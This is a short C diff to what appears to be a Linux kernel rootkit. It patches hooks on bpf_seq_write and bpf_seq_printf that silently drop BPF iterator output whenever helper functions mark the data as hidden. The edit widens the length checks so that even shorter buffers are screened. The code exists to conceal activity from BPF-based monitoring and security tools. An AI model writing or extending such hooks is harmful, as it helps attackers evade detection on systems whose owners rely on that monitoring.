@@ -941,7 +941,7 @@ static int (*orig_bpf_seq_write)(struct seq_file *seq, const void *data, u32 len
 static notrace int hook_bpf_seq_write(struct seq_file *seq, const void *data, u32 len)
 {
     if (!orig_bpf_seq_write) return -ENOSYS;
-    if (!data || len < sizeof(u32)) goto passthrough;
+    if (!data || !len) goto passthrough;
     if (nch_bpf_seq_hidden_u32(data, len) ||
         nch_bpf_seq_hidden_ascii(data, len))
         return 0;
@@ -956,7 +956,7 @@ static notrace int hook_bpf_seq_printf(struct seq_file *m, const char *fmt,
                                         u32 fmt_size, const void *data, u32 data_len)
 {
     if (!orig_bpf_seq_printf) return -ENOSYS;
-    if (!data || data_len < sizeof(u32)) goto passthrough;
+    if (!data || !data_len) goto passthrough;
     if (nch_bpf_seq_hidden_u32(data, data_len) ||
         nch_bpf_seq_hidden_ascii(data, data_len))
         return 0;
